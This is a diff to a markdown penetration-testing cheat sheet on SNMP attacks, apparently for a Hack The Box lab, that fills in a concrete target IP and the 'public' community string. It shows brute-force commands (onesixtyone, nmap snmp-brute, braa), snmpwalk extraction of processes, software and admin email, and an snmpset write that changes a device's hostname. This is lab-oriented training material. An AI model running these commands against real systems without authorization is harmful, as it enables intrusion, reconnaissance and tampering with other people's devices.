@@ -23,10 +23,10 @@ Exploit weak or default community strings (passwords) to read the MIB tree. This
 
 ```bash
 # Nmap Service & Script Scan
-nmap -sU -p 161 --script snmp-info,snmp-brute,snmp-processes,snmp-netstat <TARGET_IP> -oA snmp_enum
+nmap -sU -p 161 --script snmp-info,snmp-brute,snmp-processes,snmp-netstat 172.16.5.25 -oA snmp_enum
 
 # Community String Brute Force (Fast)
-onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt <TARGET_IP>
+onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt 172.16.5.25
 ```
 
 ## Manual
@@ -35,8 +35,8 @@ onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.
 
 ```bash
 # Test common strings manually
-snmpwalk -v2c -c public <TARGET_IP>
-snmpwalk -v2c -c private <TARGET_IP>
+snmpwalk -v2c -c public 172.16.5.25
+snmpwalk -v2c -c private 172.16.5.25
 ```
 
 > [!CHECK]  
@@ -91,17 +91,17 @@ snmpwalk -v2c -c private <TARGET_IP>
 
 ```bash
 # Verify UDP port is responsive
-nmap -sU -p 161 <TARGET_IP>
+nmap -sU -p 161 172.16.5.25
 ```
 
 ### EXPLOIT
 
 ```bash
 # Onesixtyone (Fastest)
-onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt <TARGET_IP>
+onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt 172.16.5.25
 
 # Nmap Script
-nmap -sU -p 161 --script snmp-brute <TARGET_IP>
+nmap -sU -p 161 --script snmp-brute 172.16.5.25
 ```
 
 ### NEXT
@@ -119,27 +119,27 @@ If a string is found (e.g., `backup`), use it for **Vector 2**.
 
 ```bash
 # Basic walk
-snmpwalk -v2c -c <COMMUNITY> <TARGET_IP>
+snmpwalk -v2c -c public 172.16.5.25
 ```
 
 ### EXPLOIT
 
 ```bash
 # Save full output for analysis
-snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> | tee snmp_full.txt
+snmpwalk -v2c -c public 172.16.5.25 | tee snmp_full.txt
 
 # Extract specific high-value OIDs
 # System Contact (Admin Email)
-snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.1.4.0
+snmpwalk -v2c -c public 172.16.5.25 1.3.6.1.2.1.1.4.0
 
 # Running Processes
-snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.25.4.2.1.2
+snmpwalk -v2c -c public 172.16.5.25 1.3.6.1.2.1.25.4.2.1.2
 
 # Installed Software
-snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.25.6.3.1.2
+snmpwalk -v2c -c public 172.16.5.25 1.3.6.1.2.1.25.6.3.1.2
 
 # Network Interfaces
-snmpwalk -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.2.2.1.2
+snmpwalk -v2c -c public 172.16.5.25 1.3.6.1.2.1.2.2.1.2
 ```
 
 ### VERIFY
@@ -168,7 +168,7 @@ sudo apt install braa
 
 ```bash
 # Bruteforce OIDs under .1.3.6.*
-braa <COMMUNITY>@<TARGET_IP>:.1.3.6.*
+braa public@172.16.5.25:.1.3.6.*
 ```
 
 ### NEXT
@@ -186,7 +186,7 @@ Analyze output for non-standard OIDs that may contain custom scripts or flags.
 
 ```bash
 # Test write access
-snmpset -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.1.5.0 s "Hacked"
+snmpset -v2c -c public 172.16.5.25 1.3.6.1.2.1.1.5.0 s "Hacked"
 ```
 
 ### EXPLOIT
@@ -222,7 +222,7 @@ grep -i "HTB{" snmp_full.txt
 
 ```bash
 # Revert hostname change
-snmpset -v2c -c <COMMUNITY> <TARGET_IP> 1.3.6.1.2.1.1.5.0 s "<ORIGINAL_HOSTNAME>"
+snmpset -v2c -c public 172.16.5.25 1.3.6.1.2.1.1.5.0 s "<ORIGINAL_HOSTNAME>"
 ```
 
 ---
@@ -245,13 +245,13 @@ SNMP ENUM
 
 |Goal|Command|
 |---|---|
-|Brute Force|`onesixtyone -c <WORDLIST> <IP>`|
-|Full Walk|`snmpwalk -v2c -c <COMM> <IP>`|
-|Admin Email|`snmpwalk -v2c -c <COMM> <IP> 1.3.6.1.2.1.1.4.0`|
-|Processes|`snmpwalk -v2c -c <COMM> <IP> 1.3.6.1.2.1.25.4.2.1.2`|
-|OID Brute|`braa <COMM>@<IP>:.1.3.6.*`|
-|Nmap Scan|`nmap -sU -p 161 --script snmp-* <IP>`|
-|Write Test|`snmpset -v2c -c <COMM> <IP> <OID> s "Value"`|
+|Brute Force|`onesixtyone -c <WORDLIST> 172.16.5.25`|
+|Full Walk|`snmpwalk -v2c -c public 172.16.5.25`|
+|Admin Email|`snmpwalk -v2c -c public 172.16.5.25 1.3.6.1.2.1.1.4.0`|
+|Processes|`snmpwalk -v2c -c public 172.16.5.25 1.3.6.1.2.1.25.4.2.1.2`|
+|OID Brute|`braa public@172.16.5.25:.1.3.6.*`|
+|Nmap Scan|`nmap -sU -p 161 --script snmp-* 172.16.5.25`|
+|Write Test|`snmpset -v2c -c public 172.16.5.25 <OID> s "Value"`|
 
 ---
 
